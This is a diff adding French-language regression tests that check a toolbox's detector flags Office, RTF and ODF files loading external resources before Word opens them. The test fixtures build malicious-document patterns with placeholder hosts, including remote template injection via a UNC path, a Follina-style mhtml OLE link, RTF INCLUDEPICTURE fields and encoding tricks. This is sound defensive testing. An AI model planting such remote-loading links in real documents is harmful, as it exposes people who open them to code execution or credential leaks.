@@ -340,6 +340,57 @@ check("yt-dlp : MP3 sans FFmpeg refusé", refused(lambda: ytdlp_options({**YT, "
 check("yt-dlp : fichiers partiels reconnus", all(is_partial_download(Path(n)) for n in
       ("v.mp4.part", "v.mp4.ytdl", "v.f137.mp4.part-Frag3", "v.temp.mp4")) and not is_partial_download(Path("v.mp4")))
 
+# Microsoft Office : un document qui charge des ressources extérieures n'est jamais confié à Word (vérifié avec Word :
+# modèle distant et image liée téléchargés à l'ouverture, même macros désactivées)
+from opentoolbox.tools.documents.office_bridge import remote_resources  # noqa: E402
+
+REL = "http://schemas.openxmlformats.org/officeDocument/2006/relationships/"
+
+
+def ooxml(name: str, rels: str) -> Path:
+    path = WORK / name
+    with zipfile.ZipFile(path, "w") as zf:
+        zf.writestr("word/document.xml", "<w:document xmlns:w='urn:w'/>")
+        zf.writestr("word/_rels/settings.xml.rels", f"<Relationships>{rels}</Relationships>")
+    return path
+
+
+def raw(name: str, data: bytes) -> Path:
+    (WORK / name).write_bytes(data)
+    return WORK / name
+
+
+def odf(name: str, body: str) -> Path:
+    with zipfile.ZipFile(WORK / name, "w") as zf:
+        zf.writestr("content.xml", f"<c xmlns:xlink='http://www.w3.org/1999/xlink' xmlns:draw='urn:oasis:names:tc:opendocument:xmlns:drawing:1.0' xmlns:text='urn:oasis:names:tc:opendocument:xmlns:text:1.0'>{body}</c>")
+    return WORK / name
+
+
+SUSPECTS = {
+    "modèle distant (docx)": ooxml("t.docx", f'<Relationship Id="a" Type="{REL}attachedTemplate" Target="\\\\srv\\x.dotm" TargetMode="External"/>'),
+    "image liée (docx)": ooxml("i.docx", f'<Relationship Id="a" Type="{REL}image" Target="http://x/p.png" TargetMode="External"/>'),
+    "objet OLE lié (Follina)": ooxml("o.docx", f'<Relationship Id="a" Type="{REL}oleObject" Target="mhtml:http://x/!" TargetMode="External"/>'),
+    "modèle distant (rtf)": raw("t.rtf", b"{\\rtf1{\\*\\template http://x/t.dotm}a}"),
+    "champ INCLUDEPICTURE (rtf)": raw("f.rtf", b'{\\rtf1{\\field{\\*\\fldinst INCLUDEPICTURE "http://x/p"}}}'),
+    "adresse dans un .doc (UTF-16)": raw("b.doc", b"\xd0\xcf\x11\xe0" + "\\\\srv\\t.dot".encode("utf-16-le")),
+    "image liée (odt)": odf("i.odt", '<draw:image xlink:href="http://x/p.png"/>'),
+    "zip illisible": raw("z.docx", b"PK\x03\x04abime"),
+    "image liée, guillemets simples": ooxml("q.docx", f"<Relationship Id='a' Type='{REL}image' Target='http://x/p' TargetMode='External'/>"),
+    "image liée, &#69;xternal": ooxml("e2.docx", f'<Relationship Id="a" Type="{REL}image" Target="http://x/p" TargetMode="&#69;xternal"/>'),
+    "image liée (odt), guillemets simples": odf("q.odt", "<draw:image xlink:href='http://x/p'/>"),
+}
+SAINS = {
+    "lien hypertexte (docx)": ooxml("h.docx", f'<Relationship Id="a" Type="{REL}hyperlink" Target="https://x" TargetMode="External"/>'),
+    "image intégrée (docx)": ooxml("e.docx", f'<Relationship Id="a" Type="{REL}image" Target="media/p.png"/>'),
+    "adresse dans un CSV": raw("l.csv", b"site\nhttps://exemple.fr\n"),
+    "lien hypertexte (odt)": odf("h.odt", '<text:a xlink:href="https://x">x</text:a>'),
+    ".doc sans adresse": raw("s.doc", b"\xd0\xcf\x11\xe0" + "Bonjour".encode("utf-16-le")),
+}
+for label, path in SUSPECTS.items():
+    check(f"Office évité : {label}", remote_resources(path))
+for label, path in SAINS.items():
+    check(f"Office gardé : {label}", not remote_resources(path))
+
 for f in failures:
     print(f"✖ {f}")
 print("non-régression : " + ("OK" if not failures else f"{len(failures)} ERREUR(S)"))
